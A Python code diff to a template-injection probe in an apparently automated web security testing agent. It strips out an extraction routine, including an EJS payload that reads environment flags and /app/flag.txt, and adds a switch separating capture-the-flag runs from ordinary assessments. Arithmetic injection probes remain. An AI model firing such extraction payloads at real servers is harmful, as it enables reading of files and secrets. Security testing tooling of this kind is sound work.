@@ -8,23 +8,18 @@ from typing import TYPE_CHECKING
 from urllib.parse import urljoin, urlsplit
 
 from ravage.probe_suite_parts.result import ProbeRunResult
-from ravage.probes.specialists.ssti import _ssti_extraction_payloads
 from ravage.web_core.http_probe import (
     ProbeResponse,
     ProbeSession,
     compare_responses,
     form_defaults,
 )
-from ravage.web_core.proof_recognizer import recognize_proofs
 
 if TYPE_CHECKING:
     from ravage.agent_core.agent_state import AgentState
 
 PROBE_NAME = "template_form_closure"
-PROBE_PURPOSE = (
-    "Use a preserved POST form contract to run a tiny template-dialect matrix "
-    "and immediately attempt engine-specific proof extraction."
-)
+PROBE_PURPOSE = "Check whether an observed POST form evaluates an arithmetic expression."
 
 _DIALECT_CASES: tuple[tuple[str, str, str, tuple[str, ...]], ...] = (
     ("erb", "<%= 67*11 %>", "737", ("erb", "ejs")),
@@ -48,6 +43,31 @@ _ACTION_MARKERS = (
     "template",
     "format",
 )
+_PRODUCTION_ACTION_MARKERS = (
+    "generate",
+    "preview",
+    "render",
+    "template",
+    "format",
+)
+_TEMPLATE_SIGNAL_MARKERS = (
+    "ssti",
+    "template",
+    "templatesyntaxerror",
+    "jinja",
+    "twig",
+    "freemarker",
+    "mako",
+    "velocity",
+    "erb",
+    "nunjucks",
+    "handlebars",
+    "mustache",
+    "render_template",
+    "{{",
+    "{%",
+    "<%=",
+)
 _TEXT_INPUT_TYPES = frozenset({"", "search", "text", "textarea"})
 _SKIP_INPUT_NAMES = frozenset(
     {
@@ -61,7 +81,6 @@ _SKIP_INPUT_NAMES = frozenset(
     }
 )
 _BASELINE_VALUE = "ravagebaseline"
-_MAX_EXTRACTION_PAYLOADS = 6
 _MIN_CONTRACT_SCORE = 70
 _HTTP_SERVER_ERROR_MIN = 500
 
@@ -84,15 +103,26 @@ class TemplateFormContract:
         }
 
 
-def template_form_contract(state: AgentState) -> TemplateFormContract | None:
+def template_form_contract(
+    state: AgentState,
+    *,
+    flag_objective: bool | None = None,
+) -> TemplateFormContract | None:
     """Return one evidence-backed form contract without reading target source."""
+    resolved_flag_objective = _resolve_flag_objective(state, flag_objective)
     target_url = str(state.surface.get("target_url") or "")
     description = str(state.surface.get("visible_description") or "").lower()
     prior_ssti = _prior_ssti_attempt(state)
-    description_markers = tuple(marker for marker in _DESCRIPTION_MARKERS if marker in description)
-    if not prior_ssti and not description_markers:
+    observed_template_signal = _observed_template_signal(state)
+    description_markers = (
+        tuple(marker for marker in _DESCRIPTION_MARKERS if marker in description)
+        if resolved_flag_objective
+        else ()
+    )
+    if resolved_flag_objective and not prior_ssti and not description_markers:
         return None
 
+    active_action_markers = _ACTION_MARKERS if resolved_flag_objective else _PRODUCTION_ACTION_MARKERS
     candidates: list[tuple[int, int, TemplateFormContract]] = []
     for index, form in enumerate(_mapping_sequence(state.surface.get("forms"))):
         method = str(form.get("method") or "GET").upper()
@@ -124,22 +154,36 @@ def template_form_contract(state: AgentState) -> TemplateFormContract | None:
                 continue
             action_markers = tuple(
                 marker
-                for marker in _ACTION_MARKERS
+                for marker in active_action_markers
                 if marker in endpoint.lower() or marker in name.lower()
             )
+            if (
+                not resolved_flag_objective
+                and not prior_ssti
+                and not observed_template_signal
+                and not action_markers
+            ):
+                continue
             score = 0
             score += 140 if prior_ssti else 0
+            score += 80 if (not resolved_flag_objective and observed_template_signal) else 0
             score += len(description_markers) * 35
             score += len(action_markers) * 45
-            score += 30 if any(_is_numeric_input(item) for item in inputs) else 0
+            if resolved_flag_objective:
+                score += 30 if any(_is_numeric_input(item) for item in inputs) else 0
             score += 20 if input_field.get("required") else 0
             evidence = (
                 *(("prior_ssti_attempt",) if prior_ssti else ()),
+                *(
+                    ("observed_template_signal",)
+                    if (not resolved_flag_objective and observed_template_signal)
+                    else ()
+                ),
                 *(f"description:{marker}" for marker in description_markers),
                 *(f"form:{marker}" for marker in action_markers),
                 *(
                     ("numeric_companion",)
-                    if any(_is_numeric_input(item) for item in inputs)
+                    if (resolved_flag_objective and any(_is_numeric_input(item) for item in inputs))
                     else ()
                 ),
             )
@@ -166,8 +210,10 @@ def template_form_contract(state: AgentState) -> TemplateFormContract | None:
 def probe_template_form_closure(
     session: ProbeSession,
     state: AgentState,
+    *,
+    flag_objective: bool | None = None,
 ) -> ProbeRunResult:
-    contract = template_form_contract(state)
+    contract = template_form_contract(state, flag_objective=flag_objective)
     if contract is None:
         return ProbeRunResult(
             ok=False,
@@ -255,14 +301,7 @@ def probe_template_form_closure(
             ),
             "replay": _replay(contract, fields),
         }
-        proof_finding, proof_requests = _extract_template_form_proof(
-            session,
-            form,
-            contract=contract,
-            engines=engines,
-        )
-        requests.extend(proof_requests)
-        findings.append(proof_finding or signal)
+        findings.append(signal)
         break
 
     return ProbeRunResult(
@@ -275,63 +314,6 @@ def probe_template_form_closure(
         findings=findings,
         requests=requests,
     )
-
-
-def _extract_template_form_proof(
-    session: ProbeSession,
-    form: dict[str, object],
-    *,
-    contract: TemplateFormContract,
-    engines: tuple[str, ...],
-) -> tuple[dict[str, object] | None, list[dict[str, object]]]:
-    requests: list[dict[str, object]] = []
-    payloads = _engine_extraction_payloads(engines)
-    for payload in payloads[:_MAX_EXTRACTION_PAYLOADS]:
-        fields, response = _submit_payload(
-            session,
-            form,
-            contract=contract,
-            payload=payload,
-        )
-        requests.append(
-            response.summary(body_chars=900)
-            | {
-                "probe_kind": "template_form_extract",
-                "engine_candidates": list(engines),
-                "payload": payload,
-            }
-        )
-        if _request_budget_exhausted(response):
-            break
-        proofs = recognize_proofs(response.body)
-        if not proofs:
-            continue
-        return (
-            {
-                "type": "ssti_extracted_proof",
-                "input": contract.to_json(),
-                "engine_candidates": list(engines),
-                "payload": payload,
-                "proof": proofs[0],
-                "proofs": proofs,
-                "response": response.summary(body_chars=1_200),
-                "replay": _replay(contract, fields),
-            },
-            requests,
-        )
-    return None, requests
-
-
-def _engine_extraction_payloads(engines: tuple[str, ...]) -> list[str]:
-    engine_set = set(engines)
-    payloads: list[str] = []
-    if "ejs" in engine_set:
-        payloads.append(
-            "<%= process.env.FLAG || process.env.CTF_FLAG || "
-            "require('fs').readFileSync('/app/flag.txt','utf8') %>"
-        )
-    payloads.extend(_ssti_extraction_payloads(list(engines)))
-    return list(dict.fromkeys(payloads))
 
 
 def _submit_payload(
@@ -403,6 +385,33 @@ def _replay(
         "required_fields": list(contract.required_fields),
         "encoding": "application/x-www-form-urlencoded",
     }
+
+
+def _resolve_flag_objective(state: AgentState, flag_objective: bool | None) -> bool:
+    if flag_objective is not None:
+        return flag_objective
+    surface_value = state.surface.get("flag_objective")
+    if isinstance(surface_value, bool):
+        return surface_value
+    mission = str(state.surface.get("mission") or "").strip().lower()
+    if mission in {"vulnerability_assessment", "assessment", "dast", "ordinary"}:
+        return False
+    if mission in {"flag_capture", "ctf", "flag"}:
+        return True
+    return True
+
+
+def _observed_template_signal(state: AgentState) -> bool:
+    if any(
+        "ssti" in name.lower() or "template" in name.lower()
+        for name in state.primitives
+    ):
+        return True
+    text_parts: list[str] = [str(fact) for fact in state.facts[-20:]]
+    for values in state.signals.values():
+        text_parts.extend(str(value) for value in values[-20:])
+    combined = " ".join(text_parts).lower()
+    return any(marker in combined for marker in _TEMPLATE_SIGNAL_MARKERS)
 
 
 def _prior_ssti_attempt(state: AgentState) -> bool:
